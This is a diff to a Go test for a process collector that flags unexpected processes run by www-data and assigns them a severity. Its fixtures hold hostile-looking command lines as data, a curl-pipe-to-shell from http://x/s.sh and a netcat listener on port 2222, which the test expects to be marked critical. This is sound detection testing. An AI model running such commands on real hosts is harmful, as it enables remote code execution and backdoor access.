@@ -71,15 +71,23 @@ func TestProcessUnexpectedWebUser(t *testing.T) {
 	mk("102", "33", "bash\x00-c\x00curl http://x/s.sh | sh\x00")
 	mk("103", "0", "bash\x00")
 	mk("104", "33", "nc\x00-l\x002222\x00--password=hunter2\x00")
-	allow, _ := config.CompileAll(config.Defaults().Collectors.Process.Allow)
+	mk("105", "33", "/usr/local/bin/report-gen\x00--daily\x00")
+	cfg := config.Defaults()
+	config.ApplyProfiles(&cfg, config.Host{Root: t.TempDir()}, "nginx", "php", "laravel")
+	allow, _ := config.CompileAll(cfg.Collectors.Process.Allow)
 	tmp := t.TempDir()
-	c := &Process{ProcRoot: proc, PasswdPath: passwd, WatchUsers: []string{"www-data"}, Allow: allow, TmpDirs: []string{tmp}, Interval: time.Second}
+	c := &Process{ProcRoot: proc, PasswdPath: passwd, WatchUsers: []string{"www-data"}, Allow: allow,
+		Suspicious: config.SuspiciousExec, TmpDirs: []string{tmp}, Interval: time.Second}
 	obs, _, err := c.Collect(context.Background(), "", time.Now())
 	if err != nil {
 		t.Fatal(err)
 	}
-	if len(obs) != 2 {
-		t.Fatalf("want 2 unexpected www-data processes, got %+v", obs)
+	sev := map[string]string{}
+	for _, o := range obs {
+		sev[o.Attributes["pid"].(string)] = string(o.Severity)
+	}
+	if len(obs) != 3 || sev["102"] != "critical" || sev["104"] != "critical" || sev["105"] != "warn" {
+		t.Fatalf("want bash+nc critical, unknown tool warn, artisan/php-fpm allowed; got %v", sev)
 	}
 	for _, o := range obs {
 		if o.RuleID != "process.unexpected_user" {
